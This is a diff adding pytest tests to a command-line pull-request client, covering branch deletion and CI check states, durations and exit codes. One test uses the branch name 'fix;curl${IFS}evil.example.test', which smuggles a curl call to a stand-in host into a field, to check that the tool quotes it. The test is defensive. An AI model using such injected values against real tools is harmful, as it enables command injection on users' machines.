@@ -926,6 +926,18 @@ def test_close_outside_a_checkout_keeps_the_branch_with_the_command(code_env: Co
     ) in " ".join(result.stderr.split())
 
 
+def test_the_command_for_a_kept_branch_is_quoted(code_env: CodeEnv) -> None:
+    code_env.resolve("acme/widget")
+    add_pull(code_env, head_ref="fix;curl${IFS}evil.example.test")
+    code_env.add("PATCH", f"{PULLS}/7", json=pull_request(state="closed"))
+
+    result = code_env.invoke("pr", "close", "7", "-R", "acme/widget", "-d")
+
+    assert "`git push origin --delete 'fix;curl${IFS}evil.example.test'`" in " ".join(
+        result.stderr.split()
+    )
+
+
 def test_close_of_a_fork_pull_request_keeps_the_fork_branch(code_env: CodeEnv) -> None:
     bare, head = _served(code_env)
     _clone(code_env, bare)
@@ -1374,7 +1386,7 @@ def _checks(code_env: CodeEnv, statuses: list[dict[str, Any]]) -> None:
     ],
 )
 def test_checks_exit_codes(
-    code_env: CodeEnv, statuses: list[dict[str, Any]], exit_code: int, heading: str
+    code_env: CodeEnv, terminal, statuses: list[dict[str, Any]], exit_code: int, heading: str
 ) -> None:
     code_env.resolve("acme/widget")
     add_pull(code_env)
@@ -1402,7 +1414,9 @@ def test_checks_required_only_and_json(code_env: CodeEnv) -> None:
     )
 
     assert required.exit_code == 0
-    assert "pass (required)" in required.stdout and "ci/lint" not in required.stdout
+    assert required.stdout == (
+        "ci/build\tpass\t0\thttps://ci.example.test/ci/build\tci/build success\n"
+    )
     assert machine.exit_code == 0
     assert json.loads(machine.stdout) == [
         {
@@ -1420,6 +1434,106 @@ def test_checks_required_only_and_json(code_env: CodeEnv) -> None:
             "link": "https://ci.example.test/ci/lint",
         },
     ]
+
+
+def _ci_check(job: str, state: str, seconds: int | None, **overrides: Any) -> dict[str, Any]:
+    """A CI job as an entry of the combined status."""
+    completed = f"2026-12-06T11:01:{seconds:02}Z" if seconds is not None else None
+    return status_entry(
+        f"CI / {job}",
+        state,
+        completed_at=completed,
+        creator=None,
+        description="",
+        source="ci",
+        started_at="2026-12-06T11:00:00Z",
+        target_url=f"https://app.example.test/job/{job}",
+        **overrides,
+    )
+
+
+def test_checks_of_ci_show_durations_and_skipped_jobs(code_env: CodeEnv, terminal) -> None:
+    entries = [
+        _ci_check("docs", "success", 0),
+        _ci_check("build", "success", 2),
+        _ci_check("test", "success", 5, required=True),
+        status_entry("other/tool"),
+    ]
+    status = merge_status(entries)
+    # A skipped job counts as passed; only its full record names the conclusion.
+    status["status_checks"]["check_runs"] = [
+        {
+            "conclusion": "skipped" if job == "docs" else "success",
+            "html_url": f"https://app.example.test/job/{job}",
+            "name": job,
+            "ref": f"wj_{job}",
+            "required": job == "test",
+            "status": "completed",
+        }
+        for job in ("docs", "build", "test")
+    ]
+    for _ in range(2):
+        code_env.resolve("acme/widget")
+        add_pull(code_env)
+        code_env.add("GET", f"{PULLS}/7/merge-status", json=status)
+
+    result = code_env.invoke("pr", "checks", "7", "-R", "acme/widget")
+    machine = code_env.invoke("pr", "checks", "7", "-R", "acme/widget", root_json=True)
+
+    assert result.exit_code == 0, result.output
+    assert "0 failing, 3 successful, 1 skipped, and 0 pending checks" in result.stdout
+    rows = [line for line in result.stdout.splitlines() if "example.test" in line]
+    assert [row.split("│")[2].strip() for row in rows] == [
+        "CI / test",
+        "CI / build",
+        "other/tool",
+        "CI / docs",
+    ]
+    assert "1m5s" in rows[0]
+    assert rows[3].split("│")[1].strip() == "skipping"
+    items = validate_output(machine.stdout, "pull-request-check", array=True)
+    assert items[0]["state"] == "SKIPPED" and items[0]["source"] == "ci"
+    assert items[1]["completedAt"] == "2026-12-06T11:01:02Z"
+    assert items[3]["source"] == "status" and items[3]["completedAt"] is None
+
+
+@pytest.mark.parametrize(
+    ("state", "conclusion", "bucket", "shown", "exit_code"),
+    [
+        ("error", "cancelled", "cancel", "CANCELLED", 1),
+        ("success", "neutral", "skipping", "NEUTRAL", 0),
+        # Skipped because another job failed: it blocks the merge.
+        ("failure", "skipped", "fail", "FAILURE", 1),
+    ],
+)
+def test_checks_of_ci_have_ghs_buckets(
+    code_env: CodeEnv, state: str, conclusion: str, bucket: str, shown: str, exit_code: int
+) -> None:
+    status = merge_status([_ci_check("test", state, 1)])
+    status["status_checks"]["check_runs"] = [
+        {"conclusion": conclusion, "html_url": "https://app.example.test/job/test"}
+    ]
+    for _ in range(2):
+        code_env.resolve("acme/widget")
+        add_pull(code_env)
+        code_env.add("GET", f"{PULLS}/7/merge-status", json=status)
+
+    result = code_env.invoke("pr", "checks", "7", "-R", "acme/widget")
+    machine = code_env.invoke("pr", "checks", "7", "-R", "acme/widget", "--json", "bucket,state")
+
+    assert result.exit_code == exit_code, result.output
+    assert result.stdout.split("\t")[1] == ("fail" if bucket == "cancel" else bucket)
+    assert json.loads(machine.stdout) == [{"bucket": bucket, "state": shown}]
+
+
+def test_a_check_that_waits_keeps_the_exit_status_pending(code_env: CodeEnv) -> None:
+    code_env.resolve("acme/widget")
+    add_pull(code_env)
+    _checks(code_env, [_ci_check("test", "pending", None)])
+
+    result = code_env.invoke("pr", "checks", "7", "-R", "acme/widget")
+
+    assert result.exit_code == 8
 
 
 def test_checks_root_json_matches_the_schema(code_env: CodeEnv) -> None:
